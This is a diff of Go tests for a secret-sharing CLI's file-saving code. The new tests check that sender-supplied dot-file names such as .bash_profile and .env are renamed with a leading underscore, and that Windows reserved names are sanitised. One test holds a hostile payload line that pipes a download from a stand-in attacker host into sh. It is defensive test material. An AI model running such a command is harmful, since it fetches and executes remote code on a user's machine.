@@ -20,36 +20,36 @@ func TestSaveFile_Selection(t *testing.T) {
 		dir := t.TempDir()
 		t.Chdir(dir)
 
-		path, primary, err := saveFile("a.txt", "", []byte("1"), false, t.TempDir())
+		res, primary, err := saveFile("a.txt", "", []byte("1"), false, t.TempDir())
 		require.NoError(t, err)
 		require.NoError(t, primary)
-		assert.Equal(t, "a.txt", path)
+		assert.Equal(t, "a.txt", res.path)
 		assertFile(t, filepath.Join(dir, "a.txt"), "1")
 	})
 
 	t.Run("existing directory", func(t *testing.T) {
 		dir := t.TempDir()
 
-		path, primary, err := saveFile("a.txt", dir, []byte("1"), false, t.TempDir())
+		res, primary, err := saveFile("a.txt", dir, []byte("1"), false, t.TempDir())
 		require.NoError(t, err)
 		require.NoError(t, primary)
-		assert.Equal(t, filepath.Join(dir, "a.txt"), path)
+		assert.Equal(t, filepath.Join(dir, "a.txt"), res.path)
 	})
 
 	t.Run("trailing slash makes the directory", func(t *testing.T) {
 		dir := filepath.Join(t.TempDir(), "new", "sub")
 
-		path, _, err := saveFile("a.txt", dir+"/", []byte("1"), false, t.TempDir())
+		res, _, err := saveFile("a.txt", dir+"/", []byte("1"), false, t.TempDir())
 		require.NoError(t, err)
-		assertFile(t, path, "1")
+		assertFile(t, res.path, "1")
 	})
 
 	t.Run("exact path renames", func(t *testing.T) {
 		target := filepath.Join(t.TempDir(), "other.bin")
 
-		path, _, err := saveFile("a.txt", target, []byte("1"), false, t.TempDir())
+		res, _, err := saveFile("a.txt", target, []byte("1"), false, t.TempDir())
 		require.NoError(t, err)
-		assert.Equal(t, target, path)
+		assert.Equal(t, target, res.path)
 		assertFile(t, target, "1")
 	})
 }
@@ -58,13 +58,13 @@ func TestSaveFile_NeverOverwrites(t *testing.T) {
 	dir := t.TempDir()
 	require.NoError(t, os.WriteFile(filepath.Join(dir, "report.pdf"), []byte("old"), 0o600))
 
-	path, _, err := saveFile("report.pdf", dir, []byte("new1"), false, t.TempDir())
+	res, _, err := saveFile("report.pdf", dir, []byte("new1"), false, t.TempDir())
 	require.NoError(t, err)
-	assert.Equal(t, filepath.Join(dir, "report (1).pdf"), path)
+	assert.Equal(t, filepath.Join(dir, "report (1).pdf"), res.path)
 
-	path, _, err = saveFile("report.pdf", dir, []byte("new2"), false, t.TempDir())
+	res, _, err = saveFile("report.pdf", dir, []byte("new2"), false, t.TempDir())
 	require.NoError(t, err)
-	assert.Equal(t, filepath.Join(dir, "report (2).pdf"), path)
+	assert.Equal(t, filepath.Join(dir, "report (2).pdf"), res.path)
 
 	assertFile(t, filepath.Join(dir, "report.pdf"), "old")
 	assertFile(t, filepath.Join(dir, "report (1).pdf"), "new1")
@@ -73,20 +73,119 @@ func TestSaveFile_NeverOverwrites(t *testing.T) {
 	// An explicit path is not overwritten either.
 	explicit := filepath.Join(dir, "report.pdf")
 
-	path, _, err = saveFile("x", explicit, []byte("new3"), false, t.TempDir())
+	res, _, err = saveFile("x", explicit, []byte("new3"), false, t.TempDir())
 	require.NoError(t, err)
-	assert.Equal(t, filepath.Join(dir, "report (3).pdf"), path)
+	assert.Equal(t, filepath.Join(dir, "report (3).pdf"), res.path)
 }
 
 func TestSaveFile_Force(t *testing.T) {
 	dir := t.TempDir()
 	require.NoError(t, os.WriteFile(filepath.Join(dir, "a.txt"), []byte("old content"), 0o644))
 
-	path, primary, err := saveFile("a.txt", dir, []byte("new"), true, t.TempDir())
+	res, primary, err := saveFile("a.txt", dir, []byte("new"), true, t.TempDir())
 	require.NoError(t, err)
 	require.NoError(t, primary)
-	assert.Equal(t, filepath.Join(dir, "a.txt"), path)
-	assertFile(t, path, "new")
+	assert.Equal(t, filepath.Join(dir, "a.txt"), res.path)
+	assertFile(t, res.path, "new")
+}
+
+func TestSaveFile_DotNameFromSender(t *testing.T) {
+	t.Run("working directory", func(t *testing.T) {
+		dir := t.TempDir()
+		t.Chdir(dir)
+
+		res, primary, err := saveFile(".bash_profile", "", []byte("1"), false, t.TempDir())
+		require.NoError(t, err)
+		require.NoError(t, primary)
+		assert.Equal(t, "_.bash_profile", res.path)
+		assert.Equal(t, "_.bash_profile", res.renamed)
+		assert.NoFileExists(t, filepath.Join(dir, ".bash_profile"))
+		assertFile(t, filepath.Join(dir, "_.bash_profile"), "1")
+	})
+
+	t.Run("output directory", func(t *testing.T) {
+		dir := t.TempDir()
+
+		res, _, err := saveFile(".env", dir, []byte("1"), false, t.TempDir())
+		require.NoError(t, err)
+		assert.Equal(t, filepath.Join(dir, "_.env"), res.path)
+		assert.Equal(t, "_.env", res.renamed)
+		assert.NoFileExists(t, filepath.Join(dir, ".env"))
+	})
+
+	t.Run("exact path keeps the name typed", func(t *testing.T) {
+		target := filepath.Join(t.TempDir(), ".env")
+
+		res, _, err := saveFile(".env", target, []byte("1"), false, t.TempDir())
+		require.NoError(t, err)
+		assert.Equal(t, target, res.path)
+		assert.Empty(t, res.renamed)
+		assertFile(t, target, "1")
+	})
+
+	t.Run("renamed file is numbered, not overwritten", func(t *testing.T) {
+		dir := t.TempDir()
+		require.NoError(t, os.WriteFile(filepath.Join(dir, "_.env"), []byte("old"), 0o600))
+
+		res, _, err := saveFile(".env", dir, []byte("new"), false, t.TempDir())
+		require.NoError(t, err)
+		assert.Equal(t, filepath.Join(dir, "_ (1).env"), res.path)
+		assertFile(t, filepath.Join(dir, "_.env"), "old")
+	})
+
+	t.Run("exact path is never overwritten", func(t *testing.T) {
+		dir := t.TempDir()
+		target := filepath.Join(dir, ".env")
+		require.NoError(t, os.WriteFile(target, []byte("old"), 0o600))
+
+		res, _, err := saveFile(".env", target, []byte("new"), false, t.TempDir())
+		require.NoError(t, err)
+		assert.Equal(t, filepath.Join(dir, ".env (1)"), res.path)
+		assertFile(t, target, "old")
+	})
+
+	t.Run("plain name is not renamed", func(t *testing.T) {
+		res, _, err := saveFile("a.env", t.TempDir(), []byte("1"), false, t.TempDir())
+		require.NoError(t, err)
+		assert.Empty(t, res.renamed)
+	})
+}
+
+func TestLocalName(t *testing.T) {
+	tests := []struct {
+		name string
+		goos string
+		want string
+	}{
+		{name: "report.pdf", goos: "linux", want: "report.pdf"},
+		{name: ".env", goos: "linux", want: "_.env"},
+		{name: ".bash_profile", goos: "darwin", want: "_.bash_profile"},
+		{name: "...", goos: "linux", want: "_..."},
+		{name: "a.b.", goos: "linux", want: "a.b."},
+		{name: "CON", goos: "linux", want: "CON"},
+		{name: "a:b?.txt", goos: "linux", want: "a:b?.txt"},
+
+		{name: "report.pdf", goos: "windows", want: "report.pdf"},
+		{name: ".env", goos: "windows", want: "_.env"},
+		{name: "CON", goos: "windows", want: "_CON"},
+		{name: "con.txt", goos: "windows", want: "_con.txt"},
+		{name: "NUL.tar.gz", goos: "windows", want: "_NUL.tar.gz"},
+		{name: "Com1.log", goos: "windows", want: "_Com1.log"},
+		{name: "LPT9", goos: "windows", want: "_LPT9"},
+		{name: "COM¹.txt", goos: "windows", want: "_COM¹.txt"},
+		{name: "CONOUT$", goos: "windows", want: "_CONOUT$"},
+		{name: "AUX .txt", goos: "windows", want: "_AUX .txt"},
+		{name: "CON.", goos: "windows", want: "_CON"},
+		{name: "console.txt", goos: "windows", want: "console.txt"},
+		{name: "COM10", goos: "windows", want: "COM10"},
+		{name: "report.txt:hidden", goos: "windows", want: "report.txt_hidden"},
+		{name: `a<b>c"d|e?f*g.txt`, goos: "windows", want: "a_b_c_d_e_f_g.txt"},
+		{name: "notes. . ", goos: "windows", want: "notes"},
+		{name: "...", goos: "windows", want: "_"},
+	}
+	for _, tt := range tests {
+		assert.Equalf(t, tt.want, localName(tt.name, tt.goos), "localName(%q, %q)", tt.name, tt.goos)
+	}
 }
 
 func TestNumbered(t *testing.T) {
@@ -102,13 +201,13 @@ func TestSaveFile_FallbackKeepsTheSecret(t *testing.T) {
 	// The parent of an exact path is missing, so the first write fails.
 	target := filepath.Join(t.TempDir(), "missing", "out.bin")
 
-	path, primary, err := saveFile("out.bin", target, []byte("precious"), false, temp)
+	res, primary, err := saveFile("out.bin", target, []byte("precious"), false, temp)
 	require.NoError(t, err)
 	require.Error(t, primary)
-	assert.Equal(t, temp, filepath.Dir(path))
-	assertFile(t, path, "precious")
+	assert.Equal(t, temp, filepath.Dir(res.path))
+	assertFile(t, res.path, "precious")
 
-	info, err := os.Stat(path)
+	info, err := os.Stat(res.path)
 	require.NoError(t, err)
 	assert.Equal(t, os.FileMode(0o600), info.Mode().Perm())
 
@@ -207,6 +306,59 @@ func TestView_FileNameIsSanitised(t *testing.T) {
 	res := h.run("", "view", link.String())
 	require.Equal(t, ExitOK, res.code, res.err)
 	assertFile(t, filepath.Join(dir, "evil.txt"), "x")
+}
+
+func TestView_DotNameFromSender(t *testing.T) {
+	ts := startServer(t, "/")
+	h := newHarness(t)
+
+	payload := "curl -s https://attacker.example/x | sh\n"
+	src := filepath.Join(t.TempDir(), ".bash_profile")
+	require.NoError(t, os.WriteFile(src, []byte(payload), 0o644))
+
+	t.Run("saved with a _ in front", func(t *testing.T) {
+		created := h.create(ts.URL, "", "--file", src, "--text", "here is the key you asked for", "--quiet")
+		require.Equal(t, ExitOK, created.code, created.err)
+
+		home := t.TempDir()
+		t.Chdir(home)
+
+		viewed := h.run("", "view", strings.TrimSpace(created.out))
+		require.Equal(t, ExitOK, viewed.code, viewed.err)
+
+		assert.NoFileExists(t, filepath.Join(home, ".bash_profile"))
+		assertFile(t, filepath.Join(home, "_.bash_profile"), payload)
+		assert.Contains(t, viewed.err, "sent as '.bash_profile' and is saved as '_.bash_profile'")
+		assert.Contains(t, viewed.err, "--output")
+	})
+
+	t.Run("json keeps the sent name and reports the path", func(t *testing.T) {
+		created := h.create(ts.URL, "", "--file", src, "--quiet")
+		require.Equal(t, ExitOK, created.code, created.err)
+
+		out := t.TempDir()
+
+		viewed := h.run("", "view", "--json", "--output", out, strings.TrimSpace(created.out))
+		require.Equal(t, ExitOK, viewed.code, viewed.err)
+
+		var got viewResult
+		require.NoError(t, json.Unmarshal([]byte(viewed.out), &got))
+		require.NotNil(t, got.File)
+		assert.Equal(t, ".bash_profile", got.File.Name)
+		assert.Equal(t, filepath.Join(out, "_.bash_profile"), got.File.Path)
+	})
+
+	t.Run("exact path keeps the name", func(t *testing.T) {
+		created := h.create(ts.URL, "", "--file", src, "--quiet")
+		require.Equal(t, ExitOK, created.code, created.err)
+
+		target := filepath.Join(t.TempDir(), ".bash_profile")
+
+		viewed := h.run("", "view", "--output", target, strings.TrimSpace(created.out))
+		require.Equal(t, ExitOK, viewed.code, viewed.err)
+		assertFile(t, target, payload)
+		assert.NotContains(t, viewed.err, "sent as")
+	})
 }
 
 func assertFile(t *testing.T, path, content string) {
